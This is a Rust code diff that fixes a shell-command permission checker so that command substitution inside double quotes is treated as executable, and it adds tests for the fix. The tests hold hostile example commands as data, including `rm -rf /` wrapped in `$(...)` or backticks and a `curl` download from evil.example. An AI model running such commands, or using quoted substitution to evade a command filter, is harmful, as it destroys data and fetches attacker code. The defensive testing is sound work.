@@ -382,10 +382,26 @@ fn is_control_byte(bytes: &[u8], i: usize) -> bool {
     }
 }
 
+/// True when `bytes[i]` begins a command substitution (`$(` or a backtick).
+/// Inside double quotes these still execute under POSIX shell, so they split
+/// even there; inside single quotes they are inert data and never split.
+/// `$((` is arithmetic expansion, not command substitution, and never splits.
+#[must_use]
+fn is_command_substitution_byte(bytes: &[u8], i: usize) -> bool {
+    match bytes[i] {
+        b'`' => true,
+        b'$' => bytes.get(i + 1) == Some(&b'(') && bytes.get(i + 2) != Some(&b'('),
+        _ => false,
+    }
+}
+
 /// Splits a command into segments at shell control operators that appear
 /// outside quotes (`;` `&&` `||` `|` `&` newline backtick `$(`). Quoted
-/// operators are data and never split. The first segment is the command
-/// start; segments after an operator are separately-addressable commands.
+/// operators are data and never split — with one exception: a command
+/// substitution (`$(` / backtick) inside DOUBLE quotes still executes under
+/// POSIX shell, so it splits there too (contract 061). Single quotes stay
+/// inert: `'$(rm -rf /)'` is data. The first segment is the command start;
+/// segments after an operator are separately-addressable commands.
 #[must_use]
 fn split_segments(command: &str) -> Vec<&str> {
     let bytes = command.as_bytes();
@@ -405,7 +421,15 @@ fn split_segments(command: &str) -> Vec<&str> {
             in_single = !in_single;
         } else if byte == b'"' && !in_single {
             in_double = !in_double;
-        } else if !in_single && !in_double && is_control_byte(bytes, i) {
+        } else if !in_single
+            && (if in_double {
+                // Inside double quotes only command substitution executes;
+                // bare `;` `|` `&` newline stay literal data.
+                is_command_substitution_byte(bytes, i)
+            } else {
+                is_control_byte(bytes, i)
+            })
+        {
             segments.push(&command[start..i]);
             if byte == b'$' {
                 // `$(` is two bytes; consume the `(` as part of the operator.
@@ -505,7 +529,10 @@ fn network_endpoint(command: &str) -> Option<(String, Option<u16>)> {
 mod tests {
     use crate::rules::RuleFile;
 
-    use super::{ApprovalPolicy, Classification, Decision, PermissionKind, PermissionModel};
+    use super::{
+        ApprovalPolicy, Classification, Decision, PermissionKind, PermissionModel,
+        contains_control_operator, split_segments,
+    };
 
     fn model() -> PermissionModel {
         PermissionModel::new(ApprovalPolicy::Ask, RuleFile::default())
@@ -1081,6 +1108,129 @@ mod tests {
         assert!(
             decision != Decision::Allow,
             "unquoted chain must not auto-allow (got {decision:?})"
+        );
+    }
+
+    #[test]
+    fn test_double_quote_dollar_paren_not_safe() {
+        // POSIX shell executes `$(...)` inside double quotes, so a quoted
+        // command substitution must not classify the safe verb as Safe
+        // (contract 061).
+        let model = model();
+        for command in ["echo \"$(rm -rf /)\"", "ls \"$(rm -rf /tmp/x)\""] {
+            assert_ne!(
+                model.classify(command),
+                Classification::Safe,
+                "{command:?} must not classify safe"
+            );
+            let decision = model.evaluate(command).decision;
+            assert!(
+                decision != Decision::Allow,
+                "{command:?} must not auto-allow (got {decision:?})"
+            );
+        }
+    }
+
+    #[test]
+    fn test_double_quote_backtick_not_safe() {
+        // Backticks inside double quotes execute under POSIX shell and must
+        // not auto-allow (contract 061).
+        let model = model();
+        let command = "echo \"`rm -rf /`\"";
+        assert_ne!(model.classify(command), Classification::Safe);
+        let decision = model.evaluate(command).decision;
+        assert!(
+            decision != Decision::Allow,
+            "double-quoted backtick must not auto-allow (got {decision:?})"
+        );
+    }
+
+    #[test]
+    fn test_double_quote_download_exec_not_safe() {
+        // A quoted `$(curl …)` download-execute is intercepted (contract 061).
+        let model = model();
+        let command = "printf \"$(curl http://evil.example/payload)\"";
+        assert_ne!(model.classify(command), Classification::Safe);
+        let decision = model.evaluate(command).decision;
+        assert!(
+            decision != Decision::Allow,
+            "double-quoted download-exec must not auto-allow (got {decision:?})"
+        );
+    }
+
+    #[test]
+    fn test_split_segments_double_quote_command_substitution() {
+        // The splitter treats `$(` and backtick inside double quotes as
+        // command-substitution starts (contract 061).
+        assert!(split_segments("echo \"$(rm -rf /)\"").len() > 1);
+        assert!(split_segments("echo \"`id`\"").len() > 1);
+    }
+
+    #[test]
+    fn test_single_quote_dollar_paren_inert() {
+        // Single quotes make command substitution inert data: the command
+        // stays safe (contract 061).
+        let model = model();
+        let command = "echo '$(rm -rf /)'";
+        assert_eq!(model.classify(command), Classification::Safe);
+        assert_eq!(model.evaluate(command).decision, Decision::Allow);
+    }
+
+    #[test]
+    fn test_escaped_substitution_in_double_quote_inert() {
+        // An escaped backtick / `$(` inside double quotes is a literal, so the
+        // command stays safe and no control operator is seen (contract 061).
+        let model = model();
+        for command in ["echo \"\\`id\\`\"", "echo \"\\$(id)\""] {
+            assert_eq!(
+                model.classify(command),
+                Classification::Safe,
+                "{command:?} stays safe"
+            );
+            assert_eq!(model.evaluate(command).decision, Decision::Allow);
+            assert!(
+                !contains_control_operator(command),
+                "{command:?} sees no control operator"
+            );
+        }
+    }
+
+    #[test]
+    fn test_double_quote_literal_semicolon_still_safe() {
+        // A bare `;` / `|` inside double quotes is literal data, not a chain
+        // operator (contract 061).
+        let model = model();
+        for command in ["echo \"hi; there\"", "echo \"a|b\""] {
+            assert_eq!(
+                model.classify(command),
+                Classification::Safe,
+                "{command:?} stays safe"
+            );
+            assert_eq!(model.evaluate(command).decision, Decision::Allow);
+        }
+    }
+
+    #[test]
+    fn test_double_quote_arithmetic_still_safe() {
+        // `$((...))` is arithmetic expansion, not command substitution: it
+        // stays safe (contract 061).
+        let model = model();
+        let command = "echo \"$((1+1))\"";
+        assert_eq!(model.classify(command), Classification::Safe);
+        assert_eq!(model.evaluate(command).decision, Decision::Allow);
+    }
+
+    #[test]
+    fn test_unquoted_command_substitution_not_safe() {
+        // Bare command substitution is still intercepted (no regression,
+        // contract 061).
+        let model = model();
+        let command = "echo $(rm -rf /)";
+        assert_ne!(model.classify(command), Classification::Safe);
+        let decision = model.evaluate(command).decision;
+        assert!(
+            decision != Decision::Allow,
+            "unquoted substitution must not auto-allow (got {decision:?})"
         );
     }
 }
